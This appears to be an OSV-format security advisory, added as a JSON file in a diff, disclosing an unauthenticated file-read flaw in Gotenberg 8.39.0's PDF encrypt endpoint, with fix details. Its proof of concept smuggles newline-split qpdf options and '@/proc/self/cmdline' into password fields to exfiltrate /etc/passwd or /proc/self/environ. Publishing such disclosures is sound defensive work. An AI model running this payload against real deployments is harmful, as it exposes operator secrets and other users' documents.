@@ -1,0 +1,39 @@
+{
+  "modified": "2026-11-11T07:18:02Z",
+  "published": "2026-11-11T07:18:02Z",
+  "schema_version": "1.5.0",
+  "id": "GHSA-r77c-ghhj-665p",
+  "details": "### Summary\r\n\r\n`POST /forms/pdfengines/encrypt` passes the caller-controlled `userPassword` and `ownerPassword` form fields verbatim as qpdf argv. qpdf expands any argument that begins with `@` as an argument file, and `/proc/self/cmdline` is readable by the service account, so `ownerPassword=@/proc/self/cmdline` turns the qpdf command line itself into an attacker-controlled argument source. A newline embedded in `userPassword` splits that file into crafted lines, which allows injecting `--add-attachment \u003cpath\u003e` and embedding any file readable by the `gotenberg` user into the PDF that the API returns.\r\n\r\nThe result is an unauthenticated arbitrary file read on Gotenberg 8.39.0. The attacker downloads the returned PDF, decrypts it with the injected password, and extracts the attachment.\r\n\r\n### Details\r\n\r\n`QPdf.Encrypt` builds the argument list without validating the password values (`pkg/modules/qpdf/qpdf.go:423-429`):\r\n\r\n```go\r\nargs := make([]string, 0, 14+len(engine.globalArgs))\r\nargs = append(args, inputPath)\r\nargs = append(args, engine.globalArgs...)\r\nargs = append(args, \"--replace-input\")\r\nargs = append(args, \"--encrypt\", opts.UserPassword, ownerPassword, \"256\")\r\nargs = append(args, qpdfPermissionArgs(opts.Permissions)...)\r\nargs = append(args, \"--\")\r\n```\r\n\r\nqpdf's `QPDFArgParser::handleArgFileArguments()` treats a leading `@` as \"read arguments from this file\", and `read_lines_from_file()` splits the file on newlines. Two properties combine:\r\n\r\n- `/proc/self/cmdline` contains the exact argv of the running qpdf process, including the attacker's password values, separated by NUL bytes that qpdf treats as part of the line content.\r\n- The fixed trailing arguments (`256 --`) and the attacker's newlines re-open an `--encrypt` section in the parsed argument stream, so injected options are accepted as if they came from the command line.\r\n\r\nThe service runs as uid 1001 (`gotenberg`), so the readable set is everything that user can read: `/etc/passwd`, `/etc/hostname`, `/proc/self/environ`, and the per-request working directories under `/tmp`, which hold the source files of other in-flight conversions.\r\n\r\n### Proof of concept\r\n\r\nTested against Gotenberg 8.39.0 (the current release, 2026-10-27), no authentication.\r\n\r\n**1. Create the input document**\r\n\r\n```bash\r\ncat \u003e index.html \u003c\u003c'HTML'\r\n\u003chtml\u003e\u003cbody\u003e\u003cp\u003eclean input\u003c/p\u003e\u003c/body\u003e\u003c/html\u003e\r\nHTML\r\n```\r\n\r\n**2. Convert it to a PDF**\r\n\r\n```bash\r\ncurl -s -o clean.pdf -X POST http://127.0.0.1:3000/forms/chromium/convert/html -F 'files=@index.html'\r\n```\r\n\r\n**3. Build the password payload**\r\n\r\nThe value must contain real newlines. `$'...'` expands the escapes:\r\n\r\n```bash\r\nU=$'\\n256\\n--\\n--add-attachment\\n/etc/passwd\\n--\\n--encrypt\\nA\\nB'\r\n```\r\n\r\n**4. Send the encrypt request**\r\n\r\n`ownerPassword` points qpdf at its own command line; `userPassword` splits it into injected arguments.\r\n\r\n```bash\r\ncurl -s -o enc.pdf -w 'HTTP %{http_code} size=%{size_download}\\n' -X POST http://127.0.0.1:3000/forms/pdfengines/encrypt -F 'files=@clean.pdf' --form-string \"userPassword=$U\" --form-string 'ownerPassword=@/proc/self/cmdline'\r\n```\r\n\r\nExpected:\r\n\r\n```text\r\nHTTP 200 size=8496\r\n```\r\n\r\n**5. List the attachments in the returned PDF**\r\n\r\n```bash\r\nqpdf --password=A --list-attachments enc.pdf\r\n```\r\n\r\nExpected:\r\n\r\n```text\r\npasswd -\u003e 7,0\r\n```\r\n\r\n**6. Extract the attachment**\r\n\r\n```bash\r\nqpdf --password=A --show-attachment=passwd enc.pdf\r\n```\r\n\r\nExpected (the last line proves it came from the container, not from the caller):\r\n\r\n```text\r\nroot:x:0:0:root:/root:/bin/bash\r\n...\r\ngotenberg:x:1001:1001::/home/gotenberg:/bin/bash\r\n```\r\n\r\n**7. Same technique, other files**\r\n\r\nReplace `/etc/passwd` in step 3 with `/etc/hostname` for the container hostname, or `/proc/self/environ` for the service environment.\r\n\r\n### Impact\r\n\r\nAny client that can reach the API reads files readable by the `gotenberg` account, without authentication. That includes:\r\n\r\n- `/proc/self/environ`, which holds the operator's configuration, including any secrets passed through environment variables (webhook tokens, proxy credentials, API keys for external services).\r\n- `/tmp`, where Gotenberg keeps the working directories of in-flight conversions, so one caller can read the source documents of another caller's conversion.\r\n- `/etc/passwd`, `/etc/hostname` and any mounted configuration file the service can read.\r\n\r\nOn a shared or multi-tenant deployment, this is disclosure of other users' documents. On a single-tenant deployment behind a proxy, it is still a full read of the service environment and any secret the operator put there.\r\n\r\nUnauthenticated (PR:N), no user interaction.\r\n\r\n### Recommended Remediation\r\n\r\nThe password values must never reach qpdf as raw argv. The minimal fix is to reject any password that begins with `@` or contains `\\n` or `\\r`, and to return a 400 that names the offending field — qpdf argument files and multi-line values are never legitimate PDF passwords.\r\n\r\nA stronger fix is to stop passing the password as a positional argument altogether: write the values to a mode-0600 temporary file and pass them through a mechanism qpdf does not interpret as an argument file, or invoke qpdf through a wrapper that escapes leading `@`. Either way, the validation should live in the qpdf module, next to the argument construction, so every route that encrypts inherits it.\r\n\r\nA regression test with `userPassword` containing a leading `@` and an embedded newline should assert that the API returns 400 rather than 200.\n\n### Patches\n\nFixed on `main` for 8.40.0 by [72b6d29](https://github.com/gotenberg/gotenberg/commit/72b6d2957e2e3ae976c08a6239022f77aa273d5b). QPDF receives both passwords as `--user-password=` and `--owner-password=` option values, never as positional arguments, so it no longer reads them as argument files. A password that starts with `@` or holds a newline now encrypts the PDF as typed. Gotenberg 9 doesn't run QPDF and isn't affected.\n",
+  "affected": [
+    {
+      "package": {
+        "ecosystem": "DHI",
+        "name": "gotenberg",
+        "purl": "pkg:dhi/gotenberg"
+      },
+      "ranges": [
+        {
+          "type": "SEMVER",
+          "events": [
+            {
+              "introduced": "0"
+            },
+            {
+              "fixed": "8.40.0"
+            }
+          ]
+        }
+      ],
+      "database_specific": {
+        "source_ecosystem": "go",
+        "source_package": "github.com/gotenberg/gotenberg/v8"
+      }
+    }
+  ],
+  "references": [
+    {
+      "type": "WEB",
+      "url": "https://github.com/gotenberg/gotenberg/security/advisories/GHSA-r77c-ghhj-665p"
+    }
+  ]
+}
